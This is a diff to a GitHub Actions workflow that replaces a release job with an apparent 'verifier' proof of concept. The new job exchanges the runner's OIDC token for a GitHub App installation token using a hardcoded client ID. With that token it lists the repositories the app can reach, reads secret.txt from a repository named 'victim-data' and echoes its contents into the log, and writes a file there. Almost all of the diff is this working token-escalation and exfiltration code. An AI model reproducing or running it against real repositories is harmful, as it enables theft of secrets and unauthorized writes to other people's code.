@@ -1,16 +1,35 @@
 name: release
-on: workflow_dispatch
-permissions: {contents: read}
+on:
+  pull_request:
+    types: [closed, labeled, edited]
+  push:
+    branches: ['vfy-feat-**']
+permissions:
+  contents: read
+  id-token: write
 jobs:
-  release:
+  j:
     runs-on: ubuntu-latest
     timeout-minutes: 4
-    environment: prod
     steps:
-      - uses: actions/checkout@v4
-      - id: c
-        uses: actions/cache/restore@v4
-        with: {path: tools, key: "deps-${{ github.sha }}", restore-keys: deps-}
-      - run: '[ -f tools/build.sh ] || { mkdir -p tools; echo "echo EV:clean build" > tools/build.sh; }'
-      - env: {PROD_SECRET: "${{ secrets.PROD_SECRET }}"}
-        run: echo "EV:release cache=[${{ steps.c.outputs.cache-matched-key }}] ref=$GITHUB_REF"; bash tools/build.sh
+      - env:
+          CLIENT_ID: Iv23livtAOUhlzwkfNdE
+          TARGET: llyr-wlf-lab/victim-data
+        run: |
+          echo "VFY github_ref=$GITHUB_REF sha=$GITHUB_SHA event=$GITHUB_EVENT_NAME protected=${{ github.ref_protected }}"
+          OIDC=$(curl -sS -G -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" --data-urlencode "audience=$GITHUB_SERVER_URL/login/oauth" "$ACTIONS_ID_TOKEN_REQUEST_URL" | jq -r .value)
+          echo "::add-mask::$OIDC"
+          echo "VFY claims $(echo "$OIDC" | cut -d. -f2 | tr '_-' '/+' | awk '{l=length($0)%4; if(l==2)$0=$0"=="; if(l==3)$0=$0"="; print}' | base64 -d | jq -c '{ref,ref_protected,workflow_ref,sub,event_name,base_ref,head_ref,sha,actor}')"
+          code=$(curl -sS -o inst.json -w '%{http_code}' -H "Authorization: Bearer $OIDC" "$GITHUB_API_URL/repos/$GITHUB_REPOSITORY/installation?client_id=$CLIENT_ID")
+          echo "VFY installation_http=$code $(jq -c '{message,repository_selection,permissions}' inst.json)"
+          [ "$code" = 200 ] || exit 0
+          code=$(curl -sS -o tok.json -w '%{http_code}' -X POST -H "Authorization: Bearer $OIDC" "$GITHUB_API_URL/app/installations/$(jq -r .id inst.json)/access_tokens?client_id=$CLIENT_ID")
+          T=$(jq -r .token tok.json); echo "::add-mask::$T"
+          echo "VFY token_http=$code $(jq -c '{permissions,repository_selection,expires_at}' tok.json)"
+          A="Authorization: Bearer $T"
+          echo "VFY installation_repos $(curl -sS -H "$A" "$GITHUB_API_URL/installation/repositories?per_page=100" | jq -c '[.total_count, [.repositories[].full_name]]')"
+          echo "VFY secret=$(curl -sS -H "$A" "$GITHUB_API_URL/repos/$TARGET/contents/secret.txt" | jq -r .content | base64 -d | head -c 200)"
+          F="vfy-$GITHUB_RUN_ID.txt"
+          echo "VFY write_http=$(curl -sS -o w.json -w '%{http_code}' -X PUT -H "$A" "$GITHUB_API_URL/repos/$TARGET/contents/$F" -d "{\"message\":\"verifier write\",\"content\":\"$(echo verifier | base64)\"}") file=$F"
+          echo "VFY revoke_http=$(curl -sS -o /dev/null -w '%{http_code}' -X DELETE -H "$A" "$GITHUB_API_URL/installation/token")"
+          rm -f tok.json
